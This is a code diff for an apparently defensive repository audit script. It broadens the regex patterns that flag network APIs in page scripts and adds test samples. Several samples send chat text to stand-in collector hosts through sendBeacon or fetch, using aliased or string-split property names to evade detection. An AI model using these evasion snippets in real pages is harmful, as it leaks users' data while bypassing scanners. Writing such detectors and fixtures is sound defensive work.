@@ -106,11 +106,12 @@ function scanScriptCode(code, fileLabel, { allowPaymentWorkerCall = false, isClo
   }
 
   const networkChecks = [
-    { name: 'fetch()', re: /(?:^|[^a-zA-Z0-9_$])(?:(?:window|self|globalThis|root)\s*\.\s*)?fetch\s*\(/m },
+    { name: 'fetch reference', re: /\bfetch\b/ },
+    { name: 'computed global access', re: /\b(?:globalThis|window|self|root|navigator)\s*\[/ },
     { name: 'XMLHttpRequest', re: /\bXMLHttpRequest\b/ },
     { name: 'WebSocket', re: /\bWebSocket\b/ },
     { name: 'EventSource', re: /\bEventSource\b/ },
-    { name: 'navigator.sendBeacon', re: /\bsendBeacon\s*\(/ },
+    { name: 'sendBeacon reference', re: /\bsendBeacon\b/ },
     { name: 'bracket network API access', re: /\[\s*['"`](?:fetch|XMLHttpRequest|WebSocket|EventSource|sendBeacon)['"`]\s*\]/ },
     { name: 'remote dynamic import()', re: /\bimport\s*\(\s*['"`](?:https?:|\/\/)/i }
   ];
@@ -198,7 +199,11 @@ export function auditRepo(rootDir = ROOT) {
     ['Google Generative WebSocket in page script', '<script>const ws = new WebSocket("wss://generativelanguage.googleapis.com/ws");</script>'],
     ['Sneaky api.* fetch inside PORTONE_CHECKOUT', '<script>/* PORTONE_CHECKOUT_START */ fetch("https://api.example.com/llm"); /* PORTONE_CHECKOUT_END */</script>'],
     ['External script tag', '<script src="https://cdn.example.com/sdk.js"></script>'],
+    ['Computed sendBeacon', '<script>navigator["send" + "Beacon"]("https://collector.example", text);</script>'],
+    ['Aliased sendBeacon', '<script>const beacon = navigator.sendBeacon; beacon("https://collector.example", text);</script>'],
     ['SendBeacon leak', '<script>navigator.sendBeacon("https://collect.example.com", chatText);</script>'],
+    ['Aliased fetch', '<script>const f = globalThis.fetch; f("https:" + "//example.com");</script>'],
+    ['Computed fetch', '<script>globalThis["fe" + "tch"]("https://example.com");</script>'],
     ['Bracket fetch bypass', '<script>window["fetch"]("https://example.com");</script>']
   ];
   for (const [label, html] of badSamples) {
